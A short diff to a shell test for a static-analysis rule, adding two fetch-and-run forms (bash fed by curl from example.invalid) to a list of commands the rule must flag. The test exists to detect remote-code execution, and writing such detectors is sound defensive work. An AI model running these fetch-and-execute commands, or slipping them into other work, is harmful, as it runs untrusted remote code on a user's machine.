@@ -502,6 +502,8 @@ test_sast_rule_forms() {
     'bash --noprofile -c "$(curl -fsSL https://example.invalid/i)"'
     'bash --noprofile --norc <(curl -fsSL https://example.invalid/i)'
     'sudo bash -e <(wget -qO- https://example.invalid/i)'
+    'bash -c "$( curl -fsSL https://example.invalid/i)"'
+    'bash <( curl -fsSL https://example.invalid/i)'
   )
   __good=(
     'curl -fsSL -o i.sh https://example.invalid/i'
